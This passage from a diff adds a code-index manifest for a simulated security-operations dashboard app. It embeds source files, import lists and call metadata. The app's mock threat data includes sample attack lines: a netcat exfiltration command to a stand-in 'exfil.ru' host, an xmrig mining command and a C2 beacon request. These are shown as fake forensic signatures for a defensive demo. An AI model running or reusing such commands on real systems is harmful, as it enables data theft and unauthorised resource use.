expect(config).toMatch(/axe-guard/)\r\n  })\r\n})\r\n"
+    },
+    {
+      "path": "src/main.tsx",
+      "loc": 10,
+      "role": "source",
+      "sourceText": "import {StrictMode} from 'react';\r\nimport {createRoot} from 'react-dom/client';\r\nimport App from './App.tsx';\r\nimport './index.css';\r\n\r\ncreateRoot(document.getElementById('root')!).render(\r\n  <StrictMode>\r\n    <App />\r\n  </StrictMode>,\r\n);\r\n"
+    },
+    {
+      "path": "src/simulationData.ts",
+      "loc": 107,
+      "role": "source",
+      "sourceText": "import { ThreatEvent } from './types';\r\n\r\n/**\r\n * @const MOCK_THREATS\r\n * Conjunto de dados sintéticos de alta fidelidade para simulação de incidentes.\r\n * Cobre vetores de ataque em IT (Sistemas Corporativos) e OT (Sistemas Operacionais/SCADA).\r\n */\r\nexport const MOCK_THREATS: ThreatEvent[] = [\r\n  {\r\n    id: 'TH-001',\r\n    timestamp: new Date().toISOString(),\r\n    source: 'Nó_Borda_Camaçari_VLAN40',\r\n    type: 'MOVIMENTAÇÃO_LATERAL_SCADA',\r\n    severity: 'CRITICAL',\r\n    description: 'Movimentação lateral detectada visando PLC Siemens S7-1500. Possível tentativa de manipulação de parâmetros de pressão redundante.',\r\n    payload: '0x34 0xFA 0x22 ... [S7COMM_EXPLOIT_DETECTION]',\r\n    mitigation: 'Isolar Sub-rede, Iniciar Bloqueio de Porta Zero-Trust.',\r\n    mitigationSteps: [\r\n      'Edge_DLP: Bloquear portas TCP 102 (ISO-TSAP) no segmento afetado.',\r\n      'Supervisor: Isolar logicamente a VLAN 40 do backbone corporativo.',\r\n      'RAG_Intel: Mapear tática para MITRE T0801 (Monitoramento de Protocolo ICS).',\r\n      'Recovery_Engine: Forçar rotação de chaves de autenticação nos PLCs Siemens.',\r\n      'Threat_Hunter: Varrear nós adjacentes em busca de persistência via túneis SSH.'\r\n    ]\r\n  },\r\n  {\r\n    id: 'TH-002',\r\n    timestamp: new Date().toISOString(),\r\n    source: 'Refinaria_Abreu_e_Lima_WAN',\r\n    type: 'BEACONING_RANSOMWARE',\r\n    severity: 'HIGH',\r\n    description: 'Tráfego de comando e controle (C2) de saída detectado para proxies conhecidos da dark-web LockBit 3.0 via portas não-padrão.',\r\n    payload: 'GET /v1/auth?k=9933 ... Host: onion-proxy-7722.xyz',\r\n    mitigation: 'Bloquear faixa de IP, Executar Aquisição Forense de Endpoint.',\r\n    mitigationSteps: [\r\n      'Edge_DLP: Bloquear IPs de destino e domínios .onion no proxy de borda.',\r\n      'Threat_Hunter: Localizar o processo pai originador do tráfego no host afetado.',\r\n      'RAG_Intel: Cruzar IoCs com feeds de inteligência de ameaças em tempo real.',\r\n      'Recovery_Engine: Isolar endpoint e iniciar backup offline da base de dados SQL.',\r\n      'CLevel_Reporter: Emitir alerta de risco financeiro iminente para a diretoria.'\r\n    ]\r\n  },\r\n  {\r\n    id: 'TH-003',\r\n    timestamp: new Date().toISOString(),\r\n    source: 'Bacia_de_Santos_FPSO_IoT',\r\n    type: 'EXFILTRAÇÃO_DLP',\r\n    severity: 'MEDIUM',\r\n    description: 'Volume atípico de saída de dados do servidor de modelagem de reservatório geológico via FTP sobre TLS (4.2GB em 30s).',\r\n    payload: 'zip -r data.zip /mnt/geo/data ... | nc exfil.ru 8080',\r\n    mitigation: 'Aplicar Limitação de Taxa, Autenticar Proprietário dos Dados.',\r\n    mitigationSteps: [\r\n      'Edge_DLP: Aplicar \"Traffic Shaping\" restritivo no uplink satelital.',\r\n      'Supervisor: Suspender credenciais de serviço do servidor de modelagem.',\r\n      'Threat_Hunter: Analisar logs de acesso aos arquivos para identificar o vazamento.',\r\n      'RAG_Intel: Verificar se os dados contêm PII ou segredos industriais proprietários.',\r\n      'CLevel_Reporter: Avaliar impacto regulatório de acordo com a LGPD.'\r\n    ]\r\n  },\r\n  {\r\n    id: 'TH-004',\r\n    timestamp: new Date().toISOString(),\r\n    source: 'Gateway_E-mail_VP_Corporativo',\r\n    type: 'PHISHING_IA_APRIMORADO',\r\n    severity: 'HIGH',\r\n    description: 'Tentativa de spear-phishing visando executivos C-Level usando credenciais de deepfake de voz clonada para autorização de transferência rápida.',\r\n    payload: 'Assunto: URGENTE: Autorização Financeira Q3 ... anexo: auth_token.zip',\r\n    mitigation: 'Quarentena de E-mail, Notificar Equipe de Treinamento de Segurança.',\r\n    mitigationSteps: [\r\n      'Supervisor: Revogar todos os tokens de sessão ativos da conta alvo.',\r\n      'Edge_DLP: Bloquear URLs contidas no corpo do e-mail em todo o perímetro.',\r\n      'RAG_Intel: Analisar o anexo .zip em sandbox segura para extrair payloads.',\r\n      'CLevel_Reporter: Coordenar comunicação de crise com o departamento jurídico.',\r\n      'Recovery_Engine: Habilitar MFA reforçado (hardware keys) para contas críticas.'\r\n    ]\r\n  },\r\n  {\r\n    id: 'TH-005',\r\n    timestamp: new Date().toISOString(),\r\n    source: 'Infraestrutura_Cloud_Azure_BR',\r\n    type: 'CRIPTOMINERAÇÃO_LATERAL',\r\n    severity: 'LOW',\r\n    description: 'Aumento não planejado de 400% no uso de CPU em instâncias Kubernetes voltadas para análise de dados sísmicos.',\r\n    payload: 'xmrig -o pool.supportxmr.com:443 -u [WAL_HASH]...',\r\n    mitigation: 'Terminar Pods, Atualizar Políticas de IAM.',\r\n    mitigationSteps: [\r\n      'Supervisor: Identificar pods com consumo anômalo via Prometheus.',\r\n      'Edge_DLP: Bloquear conexões de saída para pools de mineração conhecidos.',\r\n      'Recovery_Engine: Reconstruir nodes do cluster a partir de imagens imutáveis.',\r\n      'Threat_Hunter: Investigar credencial de service account possivelmente vazada.',\r\n      'RAG_Intel: Auditar permissões de Role-Based Access Control (RBAC) no cluster.'\r\n    ]\r\n  }\r\n];\r\n\r\n/**\r\n * @const AGENT_LIST\r\n * Catálogo de agentes autônomos disponíveis para orquestração.\r\n */\r\nexport const AGENT_LIST = [\r\n  'Supervisor', \r\n  'Edge_DLP', \r\n  'RAG_Intel', \r\n  'CLevel_Reporter', \r\n  'Threat_Hunter', \r\n  'Recovery_Engine'\r\n];\r\n"
+    },
+    {
+      "path": "src/types.ts",
+      "loc": 71,
+      "role": "source",
+      "sourceText": "import { ReactNode } from 'react';\r\n\r\n/**\r\n * @interface ThreatEvent\r\n * Representa um evento de ameaça cyber-física no ecossistema PetroShield.\r\n * Alinhado com a taxonomia MITRE ATT&CK para ICS (Sistemas de Controle Industrial).\r\n */\r\nexport interface ThreatEvent {\r\n  id: string; // Identificador único do incidente (ex: TH-001)\r\n  timestamp: string; // Marca temporal em formato ISO\r\n  source: string; // Origem detectada (nó de borda, refinaria, VLAN)\r\n  type: string; // Classificação da ameaça (ex: SCADA_LATERAL_MOVEMENT)\r\n  severity: 'LOW' | 'MEDIUM' | 'HIGH' | 'CRITICAL'; // Nível de impacto operacional\r\n  description: string; // Narrativa técnica detalhada do incidente\r\n  payload?: string; // Payload ou assinatura forense detectada (mock)\r\n  mitigation?: string; // Estratégia de mitigação macro\r\n  mitigationSteps?: string[]; // Passos detalhados para cada agente do pool\r\n}\r\n\r\n/**\r\n * @type SOCPhase\r\n * Define o ciclo de vida de um incidente orquestrado por agentes autônomos.\r\n * Baseado em modelos de LangGraph para fluxos de decisão iterativos.\r\n */\r\nexport type SOCPhase = \r\n  | 'INITIALIZING'  // Boot inicial do framework\r\n  | 'MONITOR'       // Ingestão de telemetria SCADA/IoT\r\n  | 'HUNT'          // Caça proativa de anomalias heurísticas\r\n  | 'DETECT'        // Reconhecimento de padrão de ataque\r\n  | 'ANALYSE'       // Análise cognitiva (Gemini AI Inference)\r\n  | 'RESPOND'       // Execução de contramedidas (DLP/LockShield)\r\n  | 'IR_RECOVERY'   // Estabilização de nós e integridade de firmware\r\n  | 'LESSONS_LEARNT'// Indexação RAG e reporte executivo\r\n  | 'STANDBY';      // Estado de repouso e monitoramento passivo\r\n\r\n/**\r\n * @interface SOCState\r\n * O \"Single Source of Truth\" do estado global da aplicação.\r\n * Implementado como um Store centralizado para simular memória de curto prazo (Short-term context).\r\n */\r\nexport interface SOCState {\r\n  phase: SOCPhase;\r\n  currentIncident: ThreatEvent | null;\r\n  logs: LogEntry[];\r\n  metrics: SOCMetrics;\r\n  connectedAgents: string[];\r\n}\r\n\r\n/**\r\n * @interface SOCMetrics\r\n * Estrutura de dados para KPIs de cibersegurança e ROI de infraestrutura.\r\n */\r\nexport interface SOCMetrics {\r\n  threatsBlocked: number;     // Contador acumulado de ameaças neutralizadas\r\n  uptimeEvaded: number;       // Horas de downtime de refino evitadas\r\n  moneySafeguarded: number;   // Valor financeiro protegido em BRL (R$)\r\n  complianceStatus: number;   // Índice de conformidade regulatória (LGPD)\r\n  networkHealth: number;      // Saúde da rede (entropia/anomalia) 0-100\r\n}\r\n\r\n/**\r\n * @interface LogEntry\r\n * Registro de auditoria gerado pelos agentes ou pelo núcleo do sistema.\r\n */\r\nexport interface LogEntry {\r\n  id: string;\r\n  timestamp: string;\r\n  agent: string; // Nome do agente que gerou o log\r\n  message: string; // Texto instrutivo ou alerta\r\n  type: 'system' | 'agent' | 'alert' | 'tool' | 'rag'; // Categoria semântica para UI\r\n}\r\n"
+    },
+    {
+      "path": "vite.config.ts",
+      "loc": 55,
+      "role": "source",
+      "sourceText": "import tailwindcss from '@tailwindcss/vite';\r\nimport react from '@vitejs/plugin-react';\r\nimport path from 'path';\r\nimport {defineConfig, loadEnv, type Plugin} from 'vite';\r\n\r\n/**\r\n * Health-endpoint plugin — serves `GET /api/health` so the hub can paint a\r\n * live status dot on the Relic Shields landing page. No external deps;\r\n * available in dev (configureServer) and preview (configurePreviewServer).\r\n */\r\nconst healthPlugin: Plugin = {\r\n  name: 'axe-guard:health',\r\n  configureServer(server) {\r\n    server.middlewares.use('/api/health', (_req, res) => {\r\n      res.setHeader('Content-Type', 'application/json');\r\n      res.setHeader('Access-Control-Allow-Origin', '*');\r\n      res.end(JSON.stringify({status: 'ok', app: 'axe-guard'}));\r\n    });\r\n  },\r\n  configurePreviewServer(server) {\r\n    server.middlewares.use('/api/health', (_req, res) => {\r\n      res.setHeader('Content-Type', 'application/json');\r\n      res.setHeader('Access-Control-Allow-Origin', '*');\r\n      res.end(JSON.stringify({status: 'ok', app: 'axe-guard'}));\r\n    });\r\n  },\r\n};\r\n\r\nexport default defineConfig(({mode}) => {\r\n  const env = loadEnv(mode, '.', '');\r\n  return {\r\n    // Sub-page routing under the unified Netlify build (see ../HUB_ARCHITECTURE.md).\r\n    base: '/axe-guard/',\r\n    plugins: [react(), tailwindcss(), healthPlugin],\r\n    define: {\r\n      'process.env.GEMINI_API_KEY': JSON.stringify(env.GEMINI_API_KEY),\r\n    },\r\n    resolve: {\r\n      alias: {\r\n        '@': path.resolve(__dirname, '.'),\r\n      },\r\n    },\r\n    server: {\r\n      // HMR is disabled in AI Studio via DISABLE_HMR env var.\r\n      // Do not modifyâfile watching is disabled to prevent flickering during agent edits.\r\n      hmr: process.env.DISABLE_HMR !== 'true',\r\n      // Port allocation is owned by the sub-project's vite.config.ts so that\r\n      // `npm run dev` works standalone (no collision with the hub on 3000).\r\n      // start-all-dev.ps1 still passes --strictPort as a defensive belt.\r\n      port: 3001,\r\n      strictPort: true,\r\n      host: '0.0.0.0',\r\n    },\r\n  };\r\n});\r\n"
+    }
+  ],
+  "packageMarkers": [
+    "package.json"
+  ],
+  "imports": [
+    {
+      "from": "src/App.tsx",
+      "specifier": "react",
+      "kind": "static",
+      "line": 1,
+      "resolved": false,
+      "names": [
+        "useEffect",
+        "useRef",
+        "useState"
+      ]
+    },
+    {
+      "from": "src/App.tsx",
+      "specifier": "motion/react",
+      "kind": "static",
+      "line": 2,
+      "resolved": false,
+      "names": [
+        "AnimatePresence",
+        "motion"
+      ]
+    },
+    {
+      "from": "src/App.tsx",
+      "specifier": "lucide-react",
+      "kind": "static",
+      "line": 3,
+      "resolved": false,
+      "names": [
+        "Activity",
+        "AlertTriangle",
+        "BarChart3",
+        "CheckCircle2",
+        "Cpu",
+        "Database",
+        "Globe",
+        "Lock",
+        "Shield",
+        "Terminal"
+      ]
+    },
+    {
+      "from": "src/App.tsx",
+      "specifier": "@google/genai",
+      "kind": "static",
+      "line": 15,
+      "resolved": false,
+      "names": [
+        "GoogleGenAI"
+      ]
+    },
+    {
+      "from": "src/App.tsx",
+      "specifier": "./types",
+      "kind": "static",
+      "line": 16,
+      "resolved": true,
+      "names": [
+        "LogEntry",
+        "SOCPhase",
+        "SOCState",
+        "ThreatEvent"
+      ],
+      "to": "src/types.ts"
+    },
+    {
+      "from": "src/App.tsx",
+      "specifier": "./simulationData",
+      "kind": "static",
+      "line": 17,
+      "resolved": true,
+      "names": [
+        "AGENT_LIST",
+        "MOCK_THREATS"
+      ],
+      "to": "src/simulationData.ts"
+    },
+    {
+      "from": "src/__tests__/smoke.test.ts",
+      "specifier": "vitest",
+      "kind": "static",
+      "line": 1,
+      "resolved": false,
+      "names": [
+        "describe",
+        "expect",
+        "it"
+      ]
+    },
+    {
+      "from": "src/__tests__/smoke.test.ts",
+      "specifier": "node:fs",
+      "kind": "static",
+      "line": 2,
+      "resolved": false,
+      "names": [
+        "readFileSync"
+      ]
+    },
+    {
+      "from": "src/__tests__/smoke.test.ts",
+      "specifier": "node:path",
+      "kind": "static",
+      "line": 3,
+      "resolved": false,
+      "names": [
+        "resolve"
+      ]
+    },
+    {
+      "from": "src/main.tsx",
+      "specifier": "react",
+      "kind": "static",
+      "line": 1,
+      "resolved": false,
+      "names": [
+        "StrictMode"
+      ]
+    },
+    {
+      "from": "src/main.tsx",
+      "specifier": "react-dom/client",
+      "kind": "static",
+      "line": 2,
+      "resolved": false,
+      "names": [
+        "createRoot"
+      ]
+    },
+    {
+      "from": "src/main.tsx",
+      "specifier": "./App.tsx",
+      "kind": "static",
+      "line": 3,
+      "resolved": true,
+      "names": [
+        "default"
+      ],
+      "to": "src/App.tsx"
+    },
+    {
+      "from": "src/main.tsx",
+      "specifier": "./index.css",
+      "kind": "static",
+      "line": 4,
+      "resolved": false
+    },
+    {
+      "from": "src/simulationData.ts",
+      "specifier": "./types",
+      "kind": "static",
+      "line": 1,
+      "resolved": true,
+      "names": [
+        "ThreatEvent"
+      ],
+      "to": "src/types.ts"
+    },
+    {
+      "from": "src/types.ts",
+      "specifier": "react",
+      "kind": "static",
+      "line": 1,
+      "resolved": false,
+      "names": [
+        "ReactNode"
+      ]
+    },
+    {
+      "from": "vite.config.ts",
+      "specifier": "@tailwindcss/vite",
+      "kind": "static",
+      "line": 1,
+      "resolved": false,
+      "names": [
+        "default"
+      ]
+    },
+    {
+      "from": "vite.config.ts",
+      "specifier": "@vitejs/plugin-react",
+      "kind": "static",
+      "line": 2,
+      "resolved": false,
+      "names": [
+        "default"
+      ]
+    },
+    {
+      "from": "vite.config.ts",
+      "specifier": "path",
+      "kind": "static",
+      "line": 3,
+      "resolved": false,
+      "names": [
+        "default"
+      ]
+    },
+    {
+      "from": "vite.config.ts",
+      "specifier": "vite",
+      "kind": "static",
+      "line": 4,
+      "resolved": false,
+      "names": [
+        "Plugin",
+        "defineConfig",
+        "loadEnv"
+      ]
+    }
+  ],
+  "symbols": [],
+  "functions": [
+    {
+      "file": "src/App.tsx",
+      "name": "AxeTorch",
+      "qualname": "AxeTorch",
+      "syntaxKind": "ArrowFunction",
+      "line": 26,
+      "endLine": 50,
+      "sourceRange": {
+        "line": 26,
+        "column": 18,
+        "endLine": 50,
+        "endColumn": 2,
+        "sha256": "141d7425594adb74c8f458d10f3acbc9fe0b0138d0f69b81915b7d668f367135"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 26
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "TerminalWindow",
+      "qualname": "TerminalWindow",
+      "syntaxKind": "ArrowFunction",
+      "line": 58,
+      "endLine": 120,
+      "sourceRange": {
+        "line": 58,
+        "column": 24,
+        "endLine": 120,
+        "endColumn": 2,
+        "sha256": "2288e539dbdb09905257b9a57acc76f5c0bfc51327a0a1ee7c05e52bb32fa32a"
+      },
+      "complexity": 7,
+      "nesting": 1,
+      "deepestLine": 62
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "MetricCard",
+      "qualname": "MetricCard",
+      "syntaxKind": "ArrowFunction",
+      "line": 127,
+      "endLine": 138,
+      "sourceRange": {
+        "line": 127,
+        "column": 20,
+        "endLine": 138,
+        "endColumn": 2,
+        "sha256": "4e89a28523944bc35182da23df5c2467161141e983acbe92d7c97f2d5b75a7ff"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 127
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "AgentStatusCard",
+      "qualname": "AgentStatusCard",
+      "syntaxKind": "ArrowFunction",
+      "line": 156,
+      "endLine": 237,
+      "sourceRange": {
+        "line": 156,
+        "column": 25,
+        "endLine": 237,
+        "endColumn": 2,
+        "sha256": "2bbb72280052e2507e96a0b2660381e364c7f274420568753440f702926dd747"
+      },
+      "complexity": 7,
+      "nesting": 0,
+      "deepestLine": 156
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "getAgentDetails",
+      "qualname": "AgentStatusCard.<locals>.getAgentDetails",
+      "syntaxKind": "ArrowFunction",
+      "line": 157,
+      "endLine": 178,
+      "sourceRange": {
+        "line": 157,
+        "column": 27,
+        "endLine": 178,
+        "endColumn": 4,
+        "sha256": "1674a858fc7c665120815a7d74999225538bd7b6b4c2fc2941b43089abaaf816"
+      },
+      "complexity": 13,
+      "nesting": 2,
+      "deepestLine": 160
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "App",
+      "qualname": "App",
+      "syntaxKind": "FunctionDeclaration",
+      "line": 241,
+      "endLine": 600,
+      "sourceRange": {
+        "line": 241,
+        "column": 1,
+        "endLine": 600,
+        "endColumn": 2,
+        "sha256": "eb89bfd663f5d1298f1fe7207195e488155f6c4774a7b23352d1cbda68f84d96"
+      },
+      "complexity": 13,
+      "nesting": 1,
+      "deepestLine": 260
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "addLog",
+      "qualname": "App.<locals>.addLog",
+      "syntaxKind": "ArrowFunction",
+      "line": 277,
+      "endLine": 289,
+      "sourceRange": {
+        "line": 277,
+        "column": 18,
+        "endLine": 289,
+        "endColumn": 4,
+        "sha256": "dd359a0e0c042a0bd38625d0b0788b7101cc0be0a58f9873f75dff2e52ed1e94"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 277
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "updatePhase",
+      "qualname": "App.<locals>.updatePhase",
+      "syntaxKind": "ArrowFunction",
+      "line": 291,
+      "endLine": 291,
+      "sourceRange": {
+        "line": 291,
+        "column": 23,
+        "endLine": 291,
+        "endColumn": 82,
+        "sha256": "518609853459589c394e3fe408effa3bea419c22d96da146906af95baa57ab74"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 291
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "getHeuristicAnalysis",
+      "qualname": "App.<locals>.getHeuristicAnalysis",
+      "syntaxKind": "ArrowFunction",
+      "line": 297,
+      "endLine": 306,
+      "sourceRange": {
+        "line": 297,
+        "column": 32,
+        "endLine": 306,
+        "endColumn": 4,
+        "sha256": "0ae5a451b0710577746517098528e63dcaf6971840cb1ac89f5ce5a26064b8e4"
+      },
+      "complexity": 2,
+      "nesting": 0,
+      "deepestLine": 297
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "startCycle",
+      "qualname": "App.<locals>.startCycle",
+      "syntaxKind": "ArrowFunction",
+      "line": 308,
+      "endLine": 421,
+      "sourceRange": {
+        "line": 308,
+        "column": 22,
+        "endLine": 421,
+        "endColumn": 4,
+        "sha256": "b511ec112beb1ba89ee8d8ef68ce4d4d2d236ebf3e06d90f2ac9978d75c70e9f"
+      },
+      "complexity": 9,
+      "nesting": 4,
+      "deepestLine": 353
+    },
+    {
+      "file": "src/App.tsx",
+      "name": "wait",
+      "qualname": "App.<locals>.wait",
+      "syntaxKind": "ArrowFunction",
+      "line": 423,
+      "endLine": 423,
+      "sourceRange": {
+        "line": 423,
+        "column": 16,
+        "endLine": 423,
+        "endColumn": 79,
+        "sha256": "8afbcaeaa0d6a01fc200733db05987f7d17179161818edccc069cb56e473817a"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 423
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "name": "<callback of describe(\"AXE-Guard vite config\")>",
+      "qualname": "<callback of describe(\"AXE-Guard vite config\")>",
+      "syntaxKind": "ArrowFunction",
+      "line": 12,
+      "endLine": 30,
+      "sourceRange": {
+        "line": 12,
+        "column": 35,
+        "endLine": 30,
+        "endColumn": 2,
+        "sha256": "7cebd114eaa212e5b22844e58cc4549ee8c2c3a03b6f00de9756fd4101a64770"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 12
+    },
+    {
+      "file": "vite.config.ts",
+      "name": "configureServer",
+      "qualname": "healthPlugin.configureServer",
+      "syntaxKind": "MethodDeclaration",
+      "line": 13,
+      "endLine": 19,
+      "sourceRange": {
+        "line": 13,
+        "column": 3,
+        "endLine": 19,
+        "endColumn": 4,
+        "sha256": "6d595e02241385374ff4cf514e9c31c045818a7c4508e0ae7021f7508caac57b"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 13
+    },
+    {
+      "file": "vite.config.ts",
+      "name": "configurePreviewServer",
+      "qualname": "healthPlugin.configurePreviewServer",
+      "syntaxKind": "MethodDeclaration",
+      "line": 20,
+      "endLine": 26,
+      "sourceRange": {
+        "line": 20,
+        "column": 3,
+        "endLine": 26,
+        "endColumn": 4,
+        "sha256": "f5f0744cdc21fd9a66ba6bdceed9a0db41b8d6c11dcf99a6acf2f8fda4adba99"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 20
+    },
+    {
+      "file": "vite.config.ts",
+      "name": "<callback of defineConfig>",
+      "qualname": "<callback of defineConfig>",
+      "syntaxKind": "ArrowFunction",
+      "line": 29,
+      "endLine": 55,
+      "sourceRange": {
+        "line": 29,
+        "column": 29,
+        "endLine": 55,
+        "endColumn": 2,
+        "sha256": "af33ab4485873e9e662e9ee9d5abf70780d32300bb53d03fe0c3181ed2bf7aef"
+      },
+      "complexity": 1,
+      "nesting": 0,
+      "deepestLine": 29
+    }
+  ],
+  "callModel": "js-ts-lexical-v6",
+  "calls": [
+    {
+      "file": "src/App.tsx",
+      "line": 59,
+      "column": 21,
+      "endLine": 59,
+      "endColumn": 49,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 61,
+      "column": 3,
+      "endLine": 65,
+      "endColumn": 13,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 87,
+      "column": 10,
+      "endLine": 107,
+      "endColumn": 11,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 161,
+      "column": 13,
+      "endLine": 161,
+      "endColumn": 58,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 180,
+      "column": 19,
+      "endLine": 180,
+      "endColumn": 36,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "getAgentDetails",
+        "line": 157,
+        "column": 27
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 191,
+      "column": 67,
+      "endLine": 191,
+      "endColumn": 104,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 224,
+      "column": 14,
+      "endLine": 231,
+      "endColumn": 15,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 229,
+      "column": 37,
+      "endLine": 229,
+      "endColumn": 74,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 242,
+      "column": 29,
+      "endLine": 254,
+      "endColumn": 5,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 256,
+      "column": 17,
+      "endLine": 256,
+      "endColumn": 34,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 258,
+      "column": 3,
+      "endLine": 275,
+      "endColumn": 9,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 265,
+      "column": 5,
+      "endLine": 265,
+      "endColumn": 93,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 266,
+      "column": 16,
+      "endLine": 266,
+      "endColumn": 180,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 266,
+      "column": 47,
+      "endLine": 266,
+      "endColumn": 174,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 267,
+      "column": 16,
+      "endLine": 267,
+      "endColumn": 152,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 267,
+      "column": 47,
+      "endLine": 267,
+      "endColumn": 145,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 268,
+      "column": 16,
+      "endLine": 268,
+      "endColumn": 66,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 268,
+      "column": 47,
+      "endLine": 268,
+      "endColumn": 59,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "startCycle",
+        "line": 308,
+        "column": 22
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 271,
+      "column": 7,
+      "endLine": 271,
+      "endColumn": 23,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 272,
+      "column": 7,
+      "endLine": 272,
+      "endColumn": 23,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 273,
+      "column": 7,
+      "endLine": 273,
+      "endColumn": 23,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 279,
+      "column": 11,
+      "endLine": 279,
+      "endColumn": 50,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 279,
+      "column": 11,
+      "endLine": 279,
+      "endColumn": 37,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 279,
+      "column": 11,
+      "endLine": 279,
+      "endColumn": 24,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 280,
+      "column": 18,
+      "endLine": 280,
+      "endColumn": 56,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 285,
+      "column": 5,
+      "endLine": 288,
+      "endColumn": 8,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 287,
+      "column": 13,
+      "endLine": 287,
+      "endColumn": 47,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 291,
+      "column": 44,
+      "endLine": 291,
+      "endColumn": 82,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 305,
+      "column": 21,
+      "endLine": 305,
+      "endColumn": 64,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 305,
+      "column": 32,
+      "endLine": 305,
+      "endColumn": 45,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 310,
+      "column": 5,
+      "endLine": 310,
+      "endColumn": 24,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "updatePhase",
+        "line": 291,
+        "column": 23
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 311,
+      "column": 5,
+      "endLine": 311,
+      "endColumn": 93,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 312,
+      "column": 5,
+      "endLine": 312,
+      "endColumn": 105,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 313,
+      "column": 5,
+      "endLine": 313,
+      "endColumn": 102,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 315,
+      "column": 11,
+      "endLine": 315,
+      "endColumn": 21,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 318,
+      "column": 28,
+      "endLine": 318,
+      "endColumn": 41,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
